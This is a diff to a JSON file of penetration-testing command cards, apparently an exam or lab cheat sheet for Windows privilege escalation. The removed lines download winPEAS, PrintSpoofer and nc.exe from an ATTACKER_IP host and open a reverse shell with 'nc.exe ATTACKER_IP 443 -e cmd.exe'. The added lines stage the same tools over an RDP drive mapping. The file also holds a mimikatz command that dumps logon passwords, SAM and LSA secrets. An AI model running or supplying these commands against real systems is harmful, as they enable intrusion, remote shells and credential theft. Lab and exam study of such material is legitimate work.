@@ -15384,84 +15384,6 @@
   ],
   "alternatives": [
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "explanation": "Serve ~/evil first (cd ~/evil && python3 -m http.server 8081). Read it with the winPEAS reading card",
-    "shell": "cmd"
-   },
-   {
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "shell": "cmd",
-    "cmd": "C:\\Windows\\Temp\\wp.exe quiet",
-    "explanation": "Run it - quiet keeps the banner and colour codes out of the output"
-   },
-   {
-    "cmd": "iwr http://ATTACKER_IP:8081/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe",
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "explanation": "Serve ~/evil first (cd ~/evil && python3 -m http.server 8081). Read it with the winPEAS reading card",
-    "shell": "ps"
-   },
-   {
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "shell": "ps",
-    "cmd": "C:\\Windows\\Temp\\wp.exe quiet",
-    "explanation": "Run it - quiet keeps the banner and colour codes out of the output"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe",
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "fallback": true,
-    "useWhen": "whoami /priv shows SeImpersonatePrivilege",
-    "explanation": "Potato to SYSTEM with nc -lvnp 443 waiting on Kali. GodPotato and the full chain are on the Potato card",
-    "shell": "cmd"
-   },
-   {
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "fallback": true,
-    "shell": "cmd",
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe C:\\Windows\\Temp\\nc.exe",
-    "explanation": "nc.exe, the payload the potato runs"
-   },
-   {
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "fallback": true,
-    "shell": "cmd",
-    "cmd": "C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
-    "explanation": "Run it with nc -lvnp 443 waiting on Kali"
-   },
-   {
-    "cmd": "iwr http://ATTACKER_IP:8081/PrintSpoofer64.exe -OutFile C:\\Windows\\Temp\\ps.exe",
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "fallback": true,
-    "useWhen": "whoami /priv shows SeImpersonatePrivilege",
-    "explanation": "Potato to SYSTEM with nc -lvnp 443 waiting on Kali. GodPotato and the full chain are on the Potato card",
-    "shell": "ps"
-   },
-   {
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "fallback": true,
-    "shell": "ps",
-    "cmd": "iwr http://ATTACKER_IP:8081/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe",
-    "explanation": "nc.exe, the payload the potato runs"
-   },
-   {
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "fallback": true,
-    "shell": "ps",
-    "cmd": "C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
-    "explanation": "Run it with nc -lvnp 443 waiting on Kali"
-   },
-   {
     "cmd": "impacket-psexec '<USER>':'<PASS>'@$IP",
     "section": "SHELL",
     "route": "Admin",
@@ -15558,6 +15480,11 @@
     "why": "whoami /all, local.txt, the full read"
    },
    {
+    "id": "v3-sa-37",
+    "title": "Run WinPEAS / PowerUp / Seatbelt",
+    "why": "no obvious privilege - enumerate"
+   },
+   {
     "id": "v3-sa-39",
     "title": "Token & privilege abuse (Potatoes)",
     "why": "SeImpersonatePrivilege"
@@ -15632,84 +15559,6 @@
     "route": "Low-priv user",
     "explanation": "Saved credentials and files a user can read - passwords in notes, KeePass databases, scripts",
     "shell": "ps"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "explanation": "Serve ~/evil first (cd ~/evil && python3 -m http.server 8081). Read the output with the winPEAS reading card",
-    "shell": "cmd"
-   },
-   {
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "shell": "cmd",
-    "cmd": "C:\\Windows\\Temp\\wp.exe quiet",
-    "explanation": "Run it - quiet keeps the banner and colour codes out of the output"
-   },
-   {
-    "cmd": "iwr http://ATTACKER_IP:8081/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe",
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "explanation": "Serve ~/evil first (cd ~/evil && python3 -m http.server 8081). Read the output with the winPEAS reading card",
-    "shell": "ps"
-   },
-   {
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "shell": "ps",
-    "cmd": "C:\\Windows\\Temp\\wp.exe quiet",
-    "explanation": "Run it - quiet keeps the banner and colour codes out of the output"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe",
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "fallback": true,
-    "useWhen": "whoami /priv shows SeImpersonatePrivilege",
-    "explanation": "Potato straight to SYSTEM with nc -lvnp 443 waiting on Kali. Full chain and GodPotato on the Potato card",
-    "shell": "cmd"
-   },
-   {
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "fallback": true,
-    "shell": "cmd",
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe C:\\Windows\\Temp\\nc.exe",
-    "explanation": "nc.exe, the payload the potato runs"
-   },
-   {
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "fallback": true,
-    "shell": "cmd",
-    "cmd": "C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
-    "explanation": "Run it with nc -lvnp 443 waiting on Kali"
-   },
-   {
-    "cmd": "iwr http://ATTACKER_IP:8081/PrintSpoofer64.exe -OutFile C:\\Windows\\Temp\\ps.exe",
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "fallback": true,
-    "useWhen": "whoami /priv shows SeImpersonatePrivilege",
-    "explanation": "Potato straight to SYSTEM with nc -lvnp 443 waiting on Kali. Full chain and GodPotato on the Potato card",
-    "shell": "ps"
-   },
-   {
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "fallback": true,
-    "shell": "ps",
-    "cmd": "iwr http://ATTACKER_IP:8081/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe",
-    "explanation": "nc.exe, the payload the potato runs"
-   },
-   {
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "fallback": true,
-    "shell": "ps",
-    "cmd": "C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
-    "explanation": "Run it with nc -lvnp 443 waiting on Kali"
    },
    {
     "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
@@ -15854,6 +15703,11 @@
     "why": "low-priv domain user: loot, spray, Kerberoast"
    },
    {
+    "id": "v3-sa-37",
+    "title": "Run WinPEAS / PowerUp / Seatbelt",
+    "why": "no obvious privilege - enumerate"
+   },
+   {
     "id": "v3-sa-39",
     "title": "Token & privilege abuse (Potatoes)",
     "why": "SeImpersonatePrivilege"
@@ -15899,16 +15753,6 @@
   "objective": "Take everything a user can take from this host and, if the account is a domain account, from the domain, then escalate on this host with the leads that produced.",
   "commands": [
    {
-    "cmd": "cmd /c \"dir /s /b C:\\Users\\local.txt C:\\Users\\proof.txt 2>nul\"",
-    "explanation": "Find the flag first - it is not always on your own Desktop. Searches every profile you can read; runs from cmd and from evil-winrm. Then type the path it prints",
-    "section": "ON THE BOX"
-   },
-   {
-    "cmd": "cmd /c \"type <PATH> & whoami & hostname & ipconfig\"",
-    "explanation": "Local.txt scores now, as a user: flag, user, host and IP in one screenshot",
-    "section": "ON THE BOX"
-   },
-   {
     "cmd": "cmd /c \"cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.xml C:\\Users\\*.kdbx C:\\Users\\*.config C:\\Users\\*.ps1 2>nul | findstr /v AppData\"",
     "explanation": "What a user can read. Saved credentials, notes, configs, KeePass files and scripts in every profile you can open. This is where the next account is written down. Wrapped in cmd /c so it runs from cmd and from an evil-winrm / PowerShell prompt",
     "section": "ON THE BOX"
@@ -15917,9 +15761,7 @@
     "cmd": "powershell -c \"iwr http://<KALI_IP>:8081/winPEASx64.exe -OutFile C:\\Users\\Public\\wp.exe\"",
     "explanation": "Pull winPEAS from ~/evil (python3 -m http.server 8081 on Kali). Runs from cmd and from evil-winrm",
     "section": "ON THE BOX"
-   }
-  ],
-  "alternatives": [
+   },
    {
     "section": "ON THE BOX",
     "cmd": "C:\\Users\\Public\\wp.exe quiet",
@@ -15930,7 +15772,9 @@
     "explanation": "A user with no rights here can be local admin on the next host. Spray the account across the set before escalating anywhere",
     "section": "FROM KALI · domain user",
     "env": "kali"
-   },
+   }
+  ],
+  "alternatives": [
    {
     "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
     "explanation": "Kerberoast every service account. Needs nothing on the box. Crack with hashcat -m 13100",
@@ -16306,6 +16150,19 @@
    {
     "cmd": "whoami /groups",
     "explanation": "No SeImpersonate: check the groups instead - Backup Operators, DnsAdmins, Server Operators have their own card"
+   },
+   {
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
+    "explanation": "Have RDP creds? Map ~/evil as a drive instead of serving it - no web server, nothing for a proxy to block",
+    "env": "kali"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe",
+    "explanation": "On the box, over the mapped drive"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\nc.exe C:\\Windows\\Temp\\nc.exe",
+    "explanation": "And the payload the potato runs"
    }
   ],
   "install": "PrintSpoofer64.exe (itm4n v1.0) and GodPotato-NET4.exe (BeichenDream v1.20) are in ~/evil on this Kali alongside nc.exe, so serving ~/evil covers the whole card offline. SweetPotato and JuicyPotatoNG are not staged - the two above cover every build on the exam.",
@@ -16715,9 +16572,13 @@
     "explanation": "PrivescCheck -Extended - another in-memory PowerShell check, a good alternative to PowerUp"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\winpeas.exe C:\\Windows\\Temp\\winpeas.exe && C:\\Windows\\Temp\\winpeas.exe",
+    "cmd": "copy \\\\tsclient\\evil\\winpeas.exe C:\\Windows\\Temp\\winpeas.exe",
     "explanation": "[RDP] Copy WinPEAS from the \\\\tsclient\\evil drive share and run it - no HTTP transfer needed",
     "note": "Only works in an RDP session with drive redirection and an evil share mounted."
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\winpeas.exe",
+    "explanation": "Run it"
    },
    {
     "cmd": "copy \\\\tsclient\\evil\\PowerUp.ps1 C:\\Windows\\Temp\\PowerUp.ps1",
@@ -17880,6 +17741,14 @@
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "ps"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\mimikatz.exe C:\\Windows\\Temp\\mk.exe",
+    "explanation": "Over RDP with ~/evil mapped (xfreerdp3 ... /drive:evil,/home/mark/evil) - no web server needed",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "fallback": true,
+    "useWhen": "you are on the box over RDP"
    },
    {
     "cmd": "C:\\Windows\\Temp\\mk.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
@@ -19427,6 +19296,14 @@
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "ps"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\mimikatz.exe C:\\Windows\\Temp\\mk.exe",
+    "explanation": "Over RDP with ~/evil mapped (xfreerdp3 ... /drive:evil,/home/mark/evil) - no web server needed",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "fallback": true,
+    "useWhen": "you are on the box over RDP"
    },
    {
     "cmd": "C:\\Windows\\Temp\\mk.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
